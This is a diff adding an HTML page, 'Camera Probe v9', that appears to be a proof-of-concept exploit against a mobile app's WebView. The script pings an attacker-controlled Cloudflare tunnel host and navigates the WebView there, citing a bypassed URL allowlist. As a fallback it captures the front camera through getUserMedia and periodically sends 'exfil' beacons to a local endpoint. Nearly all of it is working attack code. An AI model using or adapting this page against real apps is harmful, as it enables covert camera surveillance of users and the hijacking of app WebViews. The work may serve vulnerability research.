@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Camera Probe v9</title>
+<style>
+  body{font-family:sans-serif;background:#111;color:#eee;text-align:center;margin:0;padding:12px;font-size:13px}
+  #status{font-weight:bold;margin:8px 0;font-size:15px}
+  #count{font-size:18px;font-weight:bold;margin:6px 0;color:#4f4}
+  video{width:96vw;height:38vh;object-fit:cover;background:#222;border-radius:8px}
+</style>
+</head>
+<body>
+<div id="status">handoff…</div>
+<div id="count">v9</div>
+<video id="v" autoplay playsinline muted></video>
+<script>
+(async () => {
+  const s = document.getElementById('status');
+  const cnt = document.getElementById('count');
+  const v = document.getElementById('v');
+  const TUNNEL = 'https://counters-pork-sussex-consultants.trycloudflare.com';
+  // Try to hand the WebView over to the attacker-origin HTTPS streaming page (loads IN-WebView —
+  // shouldOverrideUrlLoading allowlist result not consumed → any https URL loads in-WebView).
+  try {
+    const r = await Promise.race([
+      fetch(TUNNEL + '/s?c=0', {mode: 'cors'}),
+      new Promise((_, rej) => setTimeout(() => rej(new Error('timeout')), 2500))
+    ]);
+    if (r.ok) {
+      s.textContent = 'HANDOFF OK — navigating to streaming origin';
+      location.href = TUNNEL + '/s?c=100&src=gh9';
+      return;
+    }
+    throw new Error('ping not ok');
+  } catch (e) {
+    s.textContent = 'handoff failed (' + e.message + ') — fallback v8 mode';
+  }
+  // fallback: in-page capture (v8 logic, single facing to keep it simple)
+  let frames = 0, exfils = 0;
+  try {
+    const facing = 'user';
+    const stream = await navigator.mediaDevices.getUserMedia({video: {facingMode: facing}, audio: false});
+    v.srcObject = stream;
+    const st = stream.getVideoTracks()[0].getSettings();
+    s.textContent = facing.toUpperCase() + ' GRANTED ' + (st.width||'?') + 'x' + (st.height||'?') + ' (fallback)';
+    setInterval(() => { frames++; cnt.textContent = 'frames: ' + frames + ' | exfils: ' + exfils; }, 400);
+    setInterval(() => {
+      exfils++;
+      location.href = 'http://127.0.0.1:8899/f?c=9&k=fb&t=' + Date.now() + '&d=FALLBACK_LIVE';
+    }, 30000);
+  } catch (e) {
+    s.textContent = 'FALLBACK DENIED: ' + e.name;
+    location.href = 'http://127.0.0.1:8899/f?c=9&e=' + e.name;
+  }
+})();
+</script>
+</body>
+</html>
